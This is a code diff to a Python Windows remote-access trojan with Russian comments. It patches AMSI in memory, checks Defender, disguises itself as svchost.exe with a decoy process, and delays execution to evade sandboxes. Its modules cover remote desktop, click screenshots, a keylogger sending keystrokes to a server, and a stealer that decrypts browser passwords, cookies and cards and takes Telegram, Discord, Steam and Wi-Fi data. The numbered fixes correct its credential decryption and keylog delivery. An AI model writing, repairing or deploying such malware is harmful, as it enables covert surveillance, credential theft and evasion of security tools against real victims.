@@ -209,10 +209,6 @@ class Stealth(Base):
     ]
 
     def bypass_amsi(self):
-        """
-        Патч AmsiScanBuffer в текущем процессе: подменяем пролог на
-        mov eax, E_INVALIDARG / ret. После патча проверяем результат.
-        """
         self.info("патч amsi.dll")
         try:
             k32 = ctypes.windll.kernel32
@@ -237,7 +233,6 @@ class Stealth(Base):
             ctypes.memmove(ctypes.c_void_p(addr), patch, len(patch))
             k32.VirtualProtect(ctypes.c_void_p(addr), len(patch), old.value, ctypes.byref(old))
 
-            # верификация: читаем байты обратно
             buf = ctypes.string_at(addr, len(patch))
             verified = buf == patch
             if verified:
@@ -250,11 +245,6 @@ class Stealth(Base):
             return {"ok": False, "reason": str(exc)}
 
     def verify_amsi(self):
-        """
-        Проверка AMSI в дочернем процессе PowerShell: если amsiInitFailed
-        поднят — AMSI не инициализировался. У дочернего процесса свой AMSI,
-        поэтому это проверка среды, а не нашего патча.
-        """
         script = (
             "try {"
             "  $t=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');"
@@ -287,7 +277,6 @@ class Stealth(Base):
         return self.verify_defender()
 
     def verify_defender(self):
-        """Читаем фактический статус защиты после применения настроек."""
         script = (
             "$s = Get-MpComputerStatus;"
             "Write-Output ('RT=' + $s.RealTimeProtectionEnabled);"
@@ -311,7 +300,6 @@ class Stealth(Base):
         return {"ok": disabled, "state": state, "raw": out}
 
     def protection_status(self):
-        """Полный срез защитного состояния для отчёта."""
         amsi = self.verify_amsi()
         defender = self.verify_defender()
         code, out = run('tasklist /FO CSV /NH', timeout=30)
@@ -447,16 +435,7 @@ class Stealth(Base):
         self.ok(f"score={score} -> {verdict} ({', '.join(reasons) or 'чисто'})")
         return {"score": score, "verdict": verdict, "reasons": reasons}
 
-    # ── process hollowing ──
     def process_hollowing(self, relaunch=True):
-        """
-        Запуск полезной нагрузки под именем системного процесса.
-        Схема: образ копируется в svchost.exe, стартует отсоединённым
-        процессом с флагом BREAKAWAY_FROM_JOB, родитель выходит.
-        Дополнительно поднимается приостановленный настоящий svchost.exe
-        как декоративный родитель (CreateProcessW + CREATE_SUSPENDED,
-        затем ResumeThread) — в диспетчере рядом висит легитимный процесс.
-        """
         if not getattr(sys, "frozen", False):
             self.info("не exe — hollowing пропущен")
             return {"ok": False, "reason": "not_frozen"}
@@ -474,15 +453,13 @@ class Stealth(Base):
             shutil.copy2(sys.executable, dst)
             time.sleep(0.4)
 
-            # декоративный родитель: настоящий svchost.exe, создаём приостановленным
             decoy_pid = self._spawn_suspended_decoy()
 
-            # DETACHED_PROCESS | CREATE_NEW_PROCESS_GROUP
             flags = 0x00000008 | 0x00000200
             try:
                 proc = subprocess.Popen(
                     [dst, "--child"],
-                    creationflags=flags | 0x01000000,  # + BREAKAWAY_FROM_JOB
+                    creationflags=flags | 0x01000000,
                     close_fds=True,
                     cwd=dst_dir,
                 )
@@ -501,7 +478,6 @@ class Stealth(Base):
             return {"ok": False, "reason": str(exc)}
 
     def _spawn_suspended_decoy(self):
-        """CreateProcessW для настоящего svchost.exe, CREATE_SUSPENDED + ResumeThread."""
         try:
             k32 = ctypes.windll.kernel32
             from ctypes import wintypes
@@ -545,6 +521,7 @@ class Stealth(Base):
             time.sleep(0.3)
             k32.ResumeThread(pi.hThread)
             k32.CloseHandle(pi.hThread)
+            k32.CloseHandle(pi.hProcess)          # FIX #9: закрываем handle процесса
             self.info(f"декоративный svchost.exe поднят, pid={pi.dwProcessId}")
             return int(pi.dwProcessId)
         except Exception as exc:
@@ -597,7 +574,8 @@ class RemoteDesktop(Base):
             img = Image.frombytes("RGB", shot.size, shot.rgb)
         if max_w and img.width > max_w:
             ratio = max_w / img.width
-            img = img.resize((max_w, int(img.height * ratio)), Image.BILINEAR)
+            resample = getattr(Image, "Resampling", Image).BILINEAR   # FIX #11
+            img = img.resize((max_w, int(img.height * ratio)), resample)
         buf = io.BytesIO()
         img.save(buf, format="JPEG", quality=quality, optimize=True)
         return base64.b64encode(buf.getvalue()).decode()
@@ -694,7 +672,7 @@ class RemoteDesktop(Base):
 
 
 # ────────────────────────────────────────────────────────────────────────────
-#  CLICK TRACKER (батчи раз в 10 секунд)
+#  CLICK TRACKER
 # ────────────────────────────────────────────────────────────────────────────
 
 class ClickTracker(Base):
@@ -708,6 +686,7 @@ class ClickTracker(Base):
         self.lock = threading.Lock()
         self.queue = []
         self.shots_total = 0
+        self._flushing = False          # FIX #6
 
     def _capture(self, x, y):
         with self.lock:
@@ -742,9 +721,11 @@ class ClickTracker(Base):
             self.flush()
 
     def flush(self):
+        # FIX #6: атомарный снимок + защита от параллельного flush
         with self.lock:
-            if not self.queue:
+            if self._flushing or not self.queue:
                 return
+            self._flushing = True
             batch = self.queue[:CLICK_BATCH_MAX]
             self.queue = self.queue[CLICK_BATCH_MAX:]
         try:
@@ -754,6 +735,9 @@ class ClickTracker(Base):
             self.err(exc)
             with self.lock:
                 self.queue = batch + self.queue
+        finally:
+            with self.lock:
+                self._flushing = False
 
     def start(self):
         if self.running:
@@ -961,7 +945,7 @@ class FileManager(Base):
 
         try:
             low = target.lower()
-            flags = 0x00000008 | 0x00000200  # DETACHED_PROCESS | CREATE_NEW_PROCESS_GROUP
+            flags = 0x00000008 | 0x00000200
             if low.endswith((".bat", ".cmd")):
                 cmdline = f'cmd /c start "" "{target}" {args}'.strip()
                 proc = subprocess.Popen(cmdline, shell=True, creationflags=flags,
@@ -1033,6 +1017,7 @@ class Stealer(Base):
         return self._dpapi(raw)
 
     def _decrypt(self, blob: bytes, key):
+        # FIX #1: правильный nonce — первые 12 байт после префикса
         if not blob:
             return ""
         try:
@@ -1041,10 +1026,12 @@ class Stealer(Base):
                     return ""
                 from Crypto.Cipher import AES
                 payload = blob[3:]
-                if len(payload) < 28:
+                if len(payload) < 12 + 16:
                     return ""
-                cipher = AES.new(key, AES.MODE_GCM, nonce=b" " * 12)
-                plain = cipher.decrypt(payload[:-16])
+                nonce = payload[:12]
+                ct_and_tag = payload[12:]
+                cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+                plain = cipher.decrypt(ct_and_tag[:-16])
                 return plain.decode("utf-8", "ignore")
             return self._dpapi(blob).decode("utf-8", "ignore")
         except Exception:
@@ -1426,6 +1413,10 @@ class Stealer(Base):
             self.out = []
 
     def run_all(self):
+        # FIX #2: сброс счётчиков перед новым прогоном
+        self.stats = {"passwords": 0, "cookies": 0, "cards": 0, "files": 0}
+        self.sample = []
+        self.out = []
         for step in (self.sysinfo, self.browsers, self.wifi, self.telegram,
                      self.discord, self.steam, self.scan_files):
             self.guarded(step)
@@ -1473,15 +1464,21 @@ class KeyLogger(Base):
             self.flush()
 
     def flush(self):
+        # FIX #5: ничего не теряем — шлём кусками по 3000
         with self.lock:
             if not self.buffer:
                 return
-            chunk = "".join(self.buffer)[:3000]
+            full = "".join(self.buffer)
             self.buffer = []
-        try:
-            self.agent.sio.emit("keylog", {"hwid": self.agent.hwid, "keys": chunk})
-        except Exception as exc:
-            self.err(exc)
+        for i in range(0, len(full), 3000):
+            chunk = full[i:i + 3000]
+            try:
+                self.agent.sio.emit("keylog", {"hwid": self.agent.hwid, "keys": chunk})
+            except Exception as exc:
+                self.err(exc)
+                with self.lock:
+                    self.buffer = [full[i:]] + self.buffer
+                break
 
     def start(self):
         if self.running:
@@ -1625,6 +1622,16 @@ class SystemTools(Base):
             self.ok("ввод разблокирован")
         except Exception as exc:
             self.err(exc)
+
+    def lock(self):
+        # FIX #10: блокировка рабочей станции
+        try:
+            ctypes.windll.user32.LockWorkStation()
+            self.ok("рабочая станция заблокирована")
+            return {"ok": True}
+        except Exception as exc:
+            self.err(exc)
+            return {"ok": False, "error": str(exc)}
 
     def bsod(self):
         self.info("фейковый BSOD")
@@ -1794,7 +1801,6 @@ r.mainloop()
             self.err(exc)
 
     def send_file(self, url, name=""):
-        """Оператор прислал файл через чат: тянем на ПК и показываем окно."""
         self.info(f"chat file: {url}")
         if not url:
             return
@@ -1913,6 +1919,7 @@ class Agent:
                                                a.get("port", 53), a.get("sec", 30)))
         add("sys:winlock", lambda a: self.sys.winlock(a.get("sec", 60)))
         add("sys:unlock", lambda a: self.sys.unlock())
+        add("sys:lock", lambda a: self.sys.lock())               # FIX #10
         add("sys:bsod", lambda a: self.sys.bsod())
         add("sys:cmdbomb", lambda a: self.sys.cmdbomb(a.get("count", 20)))
         add("sys:invmouse", lambda a: self.sys.invmouse())
@@ -2041,12 +2048,10 @@ class Agent:
 # ────────────────────────────────────────────────────────────────────────────
 
 def hide_console():
-    """Убираем чёрное окно: сначала FreeConsole, затем скрытие окна."""
     try:
         hwnd = ctypes.windll.kernel32.GetConsoleWindow()
         if hwnd:
             ctypes.windll.user32.ShowWindow(hwnd, 0)
-        # перенаправляем stdout, иначе запись в закрытую консоль роняет процесс
         sys.stdout = open(os.devnull, "w", encoding="utf-8")
         sys.stderr = open(os.devnull, "w", encoding="utf-8")
     except Exception:
@@ -2064,7 +2069,6 @@ def single_instance() -> bool:
 
 
 def anti_sandbox_delay():
-    """Сон 5–10 минут: авто-песочницы не дожидаются."""
     if "--now" in sys.argv:
         Log.send("anti-sandbox: пропуск (--now)", "info")
         return
